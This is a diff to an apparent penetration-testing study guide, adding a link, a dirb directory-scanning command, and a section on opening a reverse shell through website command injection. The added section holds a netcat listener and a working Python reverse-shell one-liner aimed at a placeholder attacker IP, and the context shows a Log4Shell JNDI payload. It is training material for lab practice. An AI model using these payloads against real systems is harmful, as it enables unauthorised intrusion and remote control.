@@ -25,6 +25,7 @@
 | https://osintframework.com/ | Lists various OSINT tools arranged by category |
 | https://www.exploit-db.com/ | CVE compliant archive of public exploits and corresponding vulnerable software. |
 | https://www.exploit-db.com/google-hacking-database | Google hacking samples. |
+| https://pentestmonkey.net/category/cheat-sheet | A lot of penetration testing cheat sheets. |
 | https://www.cve.org/ | Identify, define, and catalog publicly disclosed cybersecurity vulnerabilities. |
 | https://cwe.mitre.org/ | Community-developed list of common software and hardware weaknesses. |
 | https://attack.mitre.org/ | MITRE ATT&CK® is a globally-accessible knowledge base of adversary tactics and techniques based on real-world observations. The ATT&CK knowledge base is used as a foundation for the development of specific threat models and methodologies in the private sector, in government, and in the cybersecurity product and service community. |
@@ -157,7 +158,6 @@ service apache2 start
 | `traceroute www.certifiedhacker.com` | Network tracerouting. |
 | `domainfy -n www.certifiedhacker.com -t all` | [osrframework](https://www.kali.org/tools/osrframework/): Use domainfy to check with the existing domains using words and nicknames. |
 | `python3 billcipher.py` | [BillCipher](https://github.com/bahatiphill/BillCipher): Gather information such as DNS Lookup, Whois lookup, GeoIP Lookup, Subnet Lookup, Port Scanner, Page Links, Zone Transfer, HTTP Header, etc. |
-| `dirb http://www.certifiedhacker.com` | Using `dirb` to find hidden website pages. |
 
 ## Windows
 
@@ -574,6 +574,12 @@ hydra -L /home/attacker/Desktop/Wordlists/Usernames.txt -P /home/attacker/Deskto
 
 ### Identify Web Server Directories using Various Tools
 
+Using `dirb` to find hidden website pages:
+
+```bash
+dirb http://www.certifiedhacker.com
+```
+
 Gobuster is a command-oriented tool used to brute-force URIs in websites, DNS subdomains, and names of the virtual hosts on the target server.
 
 ```bash
@@ -658,6 +664,24 @@ python3 poc.py --userip 10.10.1.13 --webport 8000 --lport 9001
   - Copy `${jndi:ldap://10.10.1.13:1389/a}` to username field and type `password` in password field.
 - Sitch to the netcat (terminal 3) listener, you can see that a reverse shell is opened.
   - Use `pwd` and `whoami` and check if the reverse shell works.
+
+
+### Add Reverse Shell by Command Injection on Website
+
+If you can run commands via an input box, try to build a reverse shell.
+
+Start a listener at attacker's machine:
+```bash
+sudo nc -lvnp 9999
+```
+
+Run Python script and start a reverse shell at target machine (replace `ATTACKING-IP`):
+
+```python
+python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("ATTACKING-IP",9999));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
+```
+
+More reverse shell can be found here: https://pentestmonkey.net/cheat-sheet/shells/reverse-shell-cheat-sheet
 
 ## Windows
 
